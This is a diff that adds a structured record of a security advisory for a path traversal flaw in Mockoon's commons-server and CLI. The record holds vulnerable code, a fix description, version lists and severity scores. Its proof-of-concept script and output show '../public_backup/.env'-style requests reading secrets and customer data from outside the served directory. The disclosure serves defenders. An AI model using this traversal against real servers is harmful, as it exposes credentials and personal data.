@@ -1,0 +1,282 @@
+advisory_id: GHSA-8wqc-v2q8-vff2
+datasource_id: github_osv/GHSA-8wqc-v2q8-vff2
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-8wqc-v2q8-vff2/GHSA-8wqc-v2q8-vff2.json
+aliases:
+  - CVE-2026-59149
+summary: |
+  @Mockoon/commons-server: Path traversal in templated `filePath` lets a request escape the served directory (prefix-only base check)
+  ## Summary
+
+  A `FILE` response whose `filePath` embeds request data (e.g. `"/srv/public/{{queryParam 'name'}}"`, the documented way to let the client pick a file) is confined by `getSafeFilePath` with `resolvedPath.startsWith(staticBaseDir)`. That prefix test has no path-separator boundary, so a `../`-escaped path whose absolute form string-prefixes the base directory passes. An unauthenticated client reads files from sibling paths outside the served directory.
+
+  ## Details
+
+  `packages/commons-server/src/libs/server/server.ts`, `getSafeFilePath` (line 2315). The static base is the text before the first `{{`, resolved to an absolute path; the parsed `filePath` is then bounded by a string-prefix check:
+
+  ```ts
+  const staticBaseDir = staticBaseMatch ? resolve(staticBaseMatch[1]) : null;     // 2336
+  const parsedFilePath = TemplateParser({ ... request ... });                     // request-controlled
+  const resolvedPath = resolvePath(parsedFilePath);
+
+  if (isPathAbsolute) {
+    if (!staticBaseDir || !resolvedPath.startsWith(staticBaseDir)) {              // 2355
+      throw new Error(`Access to absolute path outside of the original static base directory (${resolvedPath})`);
+    }
+  } else if (!resolvedPath.startsWith(this.options.environmentDirectory)) {       // 2362
+    throw new Error(`Access to relative path outside of the environment base directory (${resolvedPath})`);
+  }
+  ```
+
+  With `"/srv/public/{{queryParam 'name'}}"`, `staticBaseDir = /srv/public`. A request `name=../public_backup/.env` resolves to `/srv/public_backup/.env`, and `"/srv/public_backup/.env".startsWith("/srv/public")` is `true` → served. Any sibling whose absolute path begins with the string `/srv/public` is reachable; the relative branch (`:2362`) is the same against `environmentDirectory`. A correct check appends `sep` to the base, or rejects when `relative(base, resolvedPath)` starts with `..`.
+
+  `filePath` is request-controlled (`queryParam`/`urlParam`/header/body via `TemplateParser`) for every `FILE` response: HTTP `sendFile` (`:1762`), WebSocket (`:1145`), callbacks (`:1586`).
+
+  ## PoC
+
+  ```sh
+  cat > /tmp/poc.sh <<'POC'
+  set -e
+  mkdir -p /work/public /work/public_backup && cd /work
+  echo 'public landing page' > public/index.txt
+  echo 'AWS_SECRET_ACCESS_KEY=redacted' > public_backup/.env
+  echo 'Michael, michael@example.com, 555-22-7741' > public_backup/customers.csv
+  cat > env.json <<'JSON'
+  {"uuid":"00000000-0000-0000-0000-000000000001","lastMigration":33,"name":"f","port":3000,"hostname":"","folders":[],
+  "routes":[{"uuid":"11111111-0000-0000-0000-000000000001","type":"http","documentation":"","method":"get","endpoint":"download",
+  "responses":[{"uuid":"22222222-0000-0000-0000-000000000001","body":"","latency":0,"statusCode":200,"label":"","headers":[],
+  "bodyType":"FILE","filePath":"/work/public/{{queryParam 'name'}}","sendFileAsBody":true,"rules":[],"rulesOperator":"OR",
+  "disableTemplating":false,"fallbackTo404":false,"default":true,"crudKey":"id","callbacks":[]}],
+  "responseMode":null,"streamingMode":null,"streamingInterval":0}],
+  "rootChildren":[{"type":"route","uuid":"11111111-0000-0000-0000-000000000001"}],
+  "proxyMode":false,"proxyHost":"","proxyRemovePrefix":false,
+  "tlsOptions":{"enabled":false,"type":"CERT","pfxPath":"","certPath":"","keyPath":"","caPath":"","passphrase":""},
+  "cors":true,"headers":[],"proxyReqHeaders":[],"proxyResHeaders":[],"data":[]}
+  JSON
+  npm i -g @mockoon/cli@9.6.1 >/dev/null 2>&1
+  mockoon-cli start --data env.json --port 3000 >/tmp/srv.log 2>&1 &
+  sleep 6
+  node -e '
+  const UA={headers:{"User-Agent":"Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0"}};
+  const g=async(q)=>{const r=await fetch("http://127.0.0.1:3000/download?name="+encodeURIComponent(q),UA);return (await r.text()).trim();};
+  (async()=>{
+   console.log("[*] intended file (public/index.txt)    :",await g("index.txt"));
+   console.log("[+] escape -> ../public_backup/.env     :",await g("../public_backup/.env"));
+   console.log("[+] escape -> ../public_backup/customers:",await g("../public_backup/customers.csv"));
+  })();'
+  POC
+  docker run --rm -v /tmp/poc.sh:/poc.sh:ro node:20-bookworm-slim bash /poc.sh
+  ```
+
+  Output:
+
+  ```text
+  [*] intended file (public/index.txt)    : public landing page
+  [+] escape -> ../public_backup/.env     : AWS_SECRET_ACCESS_KEY=redacted
+  [+] escape -> ../public_backup/customers: Michael, michael@example.com, 555-22-7741
+  ```
+
+  `../public_backup/.env` and `../public_backup/customers.csv` are served, outside `/work/public/`, because their absolute paths string-prefix `/work/public`
+impacted_packages:
+  - purl: pkg:npm/%40mockoon/commons-server
+    affected_versions: vers:npm/<=9.6.1
+    fixed_versions: vers:npm/9.7.0
+    affected_packages:
+      - pkg:npm/%40mockoon/commons-server@1.0.0
+      - pkg:npm/%40mockoon/commons-server@1.0.1
+      - pkg:npm/%40mockoon/commons-server@1.0.2
+      - pkg:npm/%40mockoon/commons-server@1.0.3
+      - pkg:npm/%40mockoon/commons-server@1.0.4
+      - pkg:npm/%40mockoon/commons-server@1.0.5
+      - pkg:npm/%40mockoon/commons-server@1.1.0
+      - pkg:npm/%40mockoon/commons-server@1.1.1
+      - pkg:npm/%40mockoon/commons-server@1.2.0
+      - pkg:npm/%40mockoon/commons-server@1.2.1
+      - pkg:npm/%40mockoon/commons-server@2.0.0
+      - pkg:npm/%40mockoon/commons-server@2.1.0
+      - pkg:npm/%40mockoon/commons-server@2.1.1
+      - pkg:npm/%40mockoon/commons-server@2.2.0
+      - pkg:npm/%40mockoon/commons-server@2.2.1
+      - pkg:npm/%40mockoon/commons-server@2.3.0
+      - pkg:npm/%40mockoon/commons-server@2.3.1
+      - pkg:npm/%40mockoon/commons-server@2.4.0
+      - pkg:npm/%40mockoon/commons-server@2.5.0
+      - pkg:npm/%40mockoon/commons-server@2.6.0
+      - pkg:npm/%40mockoon/commons-server@2.7.0
+      - pkg:npm/%40mockoon/commons-server@2.8.0
+      - pkg:npm/%40mockoon/commons-server@2.9.0
+      - pkg:npm/%40mockoon/commons-server@2.10.0
+      - pkg:npm/%40mockoon/commons-server@2.11.0
+      - pkg:npm/%40mockoon/commons-server@2.11.1
+      - pkg:npm/%40mockoon/commons-server@2.11.2
+      - pkg:npm/%40mockoon/commons-server@2.12.0
+      - pkg:npm/%40mockoon/commons-server@2.13.0
+      - pkg:npm/%40mockoon/commons-server@2.14.0
+      - pkg:npm/%40mockoon/commons-server@2.14.1
+      - pkg:npm/%40mockoon/commons-server@2.15.0
+      - pkg:npm/%40mockoon/commons-server@2.15.1
+      - pkg:npm/%40mockoon/commons-server@2.15.2
+      - pkg:npm/%40mockoon/commons-server@2.15.3
+      - pkg:npm/%40mockoon/commons-server@2.15.4
+      - pkg:npm/%40mockoon/commons-server@2.15.5
+      - pkg:npm/%40mockoon/commons-server@2.16.0
+      - pkg:npm/%40mockoon/commons-server@2.16.1
+      - pkg:npm/%40mockoon/commons-server@2.16.2
+      - pkg:npm/%40mockoon/commons-server@2.16.3
+      - pkg:npm/%40mockoon/commons-server@2.16.4
+      - pkg:npm/%40mockoon/commons-server@3.0.0
+      - pkg:npm/%40mockoon/commons-server@3.1.0
+      - pkg:npm/%40mockoon/commons-server@3.2.0
+      - pkg:npm/%40mockoon/commons-server@3.2.1
+      - pkg:npm/%40mockoon/commons-server@3.3.0
+      - pkg:npm/%40mockoon/commons-server@3.4.0
+      - pkg:npm/%40mockoon/commons-server@3.5.0
+      - pkg:npm/%40mockoon/commons-server@3.6.0
+      - pkg:npm/%40mockoon/commons-server@4.0.0
+      - pkg:npm/%40mockoon/commons-server@4.1.0
+      - pkg:npm/%40mockoon/commons-server@5.0.0
+      - pkg:npm/%40mockoon/commons-server@5.1.0
+      - pkg:npm/%40mockoon/commons-server@6.0.0
+      - pkg:npm/%40mockoon/commons-server@6.0.1
+      - pkg:npm/%40mockoon/commons-server@6.1.0
+      - pkg:npm/%40mockoon/commons-server@6.2.0
+      - pkg:npm/%40mockoon/commons-server@7.0.0
+      - pkg:npm/%40mockoon/commons-server@8.0.0
+      - pkg:npm/%40mockoon/commons-server@8.1.0
+      - pkg:npm/%40mockoon/commons-server@8.1.1
+      - pkg:npm/%40mockoon/commons-server@8.2.0
+      - pkg:npm/%40mockoon/commons-server@8.2.1
+      - pkg:npm/%40mockoon/commons-server@8.2.2
+      - pkg:npm/%40mockoon/commons-server@8.3.0
+      - pkg:npm/%40mockoon/commons-server@8.4.0
+      - pkg:npm/%40mockoon/commons-server@8.4.1-alpha.1
+      - pkg:npm/%40mockoon/commons-server@9.0.0
+      - pkg:npm/%40mockoon/commons-server@9.1.0
+      - pkg:npm/%40mockoon/commons-server@9.2.0
+      - pkg:npm/%40mockoon/commons-server@9.3.0-beta.1
+      - pkg:npm/%40mockoon/commons-server@9.3.0-beta.2
+      - pkg:npm/%40mockoon/commons-server@9.3.0
+      - pkg:npm/%40mockoon/commons-server@9.4.0
+      - pkg:npm/%40mockoon/commons-server@9.5.0
+      - pkg:npm/%40mockoon/commons-server@9.6.0
+      - pkg:npm/%40mockoon/commons-server@9.6.1
+    fixed_packages:
+      - pkg:npm/%40mockoon/commons-server@9.7.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:npm/%40mockoon/cli
+    affected_versions: vers:npm/<=9.6.1
+    fixed_versions: vers:npm/9.7.0
+    affected_packages:
+      - pkg:npm/%40mockoon/cli@0.1.0-beta.0
+      - pkg:npm/%40mockoon/cli@0.1.0-beta.1
+      - pkg:npm/%40mockoon/cli@0.1.0-beta.2
+      - pkg:npm/%40mockoon/cli@0.1.0-beta.5
+      - pkg:npm/%40mockoon/cli@0.1.0-beta.6
+      - pkg:npm/%40mockoon/cli@0.1.0-beta.7
+      - pkg:npm/%40mockoon/cli@0.1.0-beta.8
+      - pkg:npm/%40mockoon/cli@0.1.0-beta.9
+      - pkg:npm/%40mockoon/cli@0.1.0-beta.10
+      - pkg:npm/%40mockoon/cli@0.1.0-beta.11
+      - pkg:npm/%40mockoon/cli@0.1.0-beta.12
+      - pkg:npm/%40mockoon/cli@1.0.0
+      - pkg:npm/%40mockoon/cli@1.0.1
+      - pkg:npm/%40mockoon/cli@1.1.0
+      - pkg:npm/%40mockoon/cli@1.2.0
+      - pkg:npm/%40mockoon/cli@1.2.1
+      - pkg:npm/%40mockoon/cli@1.3.0
+      - pkg:npm/%40mockoon/cli@1.4.0
+      - pkg:npm/%40mockoon/cli@1.5.0
+      - pkg:npm/%40mockoon/cli@1.5.1
+      - pkg:npm/%40mockoon/cli@1.6.0
+      - pkg:npm/%40mockoon/cli@1.6.1
+      - pkg:npm/%40mockoon/cli@1.6.2
+      - pkg:npm/%40mockoon/cli@2.0.0
+      - pkg:npm/%40mockoon/cli@2.1.0
+      - pkg:npm/%40mockoon/cli@2.2.0
+      - pkg:npm/%40mockoon/cli@2.2.1
+      - pkg:npm/%40mockoon/cli@2.3.0
+      - pkg:npm/%40mockoon/cli@2.4.0
+      - pkg:npm/%40mockoon/cli@3.0.0
+      - pkg:npm/%40mockoon/cli@3.1.0
+      - pkg:npm/%40mockoon/cli@4.0.0
+      - pkg:npm/%40mockoon/cli@4.1.0
+      - pkg:npm/%40mockoon/cli@5.0.0
+      - pkg:npm/%40mockoon/cli@5.1.0
+      - pkg:npm/%40mockoon/cli@6.0.0
+      - pkg:npm/%40mockoon/cli@6.0.1
+      - pkg:npm/%40mockoon/cli@6.1.0
+      - pkg:npm/%40mockoon/cli@6.2.0
+      - pkg:npm/%40mockoon/cli@7.0.0
+      - pkg:npm/%40mockoon/cli@8.0.0
+      - pkg:npm/%40mockoon/cli@8.1.0
+      - pkg:npm/%40mockoon/cli@8.1.1
+      - pkg:npm/%40mockoon/cli@8.2.0
+      - pkg:npm/%40mockoon/cli@8.3.0
+      - pkg:npm/%40mockoon/cli@8.4.0
+      - pkg:npm/%40mockoon/cli@9.0.0
+      - pkg:npm/%40mockoon/cli@9.1.0
+      - pkg:npm/%40mockoon/cli@9.2.0
+      - pkg:npm/%40mockoon/cli@9.3.0
+      - pkg:npm/%40mockoon/cli@9.4.0
+      - pkg:npm/%40mockoon/cli@9.5.0
+      - pkg:npm/%40mockoon/cli@9.6.0
+      - pkg:npm/%40mockoon/cli@9.6.1
+    fixed_packages:
+      - pkg:npm/%40mockoon/cli@9.7.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/mockoon/mockoon
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/mockoon/mockoon
+        commit: b42bdfb7f82e83f0e81bea8e6fe41adf5ec82585
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '6.5'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:N/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-8wqc-v2q8-vff2/GHSA-8wqc-v2q8-vff2.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-22
+  - CWE-23
+references:
+  - url: https://github.com/mockoon/mockoon
+    reference_type:
+    reference_id:
+  - url: https://github.com/mockoon/mockoon/pull/2255
+    reference_type: other
+    reference_id: 2255
+  - url: https://mockoon.com/releases/9.7.0
+    reference_type: other
+    reference_id: 9.7.0
+  - url: https://github.com/mockoon/mockoon/commit/b42bdfb7f82e83f0e81bea8e6fe41adf5ec82585
+    reference_type: other
+    reference_id: b42bdfb7f82e83f0e81bea8e6fe41adf5ec82585
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-59149
+    reference_type:
+    reference_id: CVE-2026-59149
+  - url: https://github.com/mockoon/mockoon/security/advisories/GHSA-8wqc-v2q8-vff2
+    reference_type: other
+    reference_id: GHSA-8wqc-v2q8-vff2
+  - url: https://github.com/mockoon/mockoon/releases/tag/v9.7.0
+    reference_type: other
+    reference_id: v9.7.0
+exploits: []
+status: Published
+date_published: '2026-09-11 22:04:32+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '5.9'
+  risk_score: '3.0'
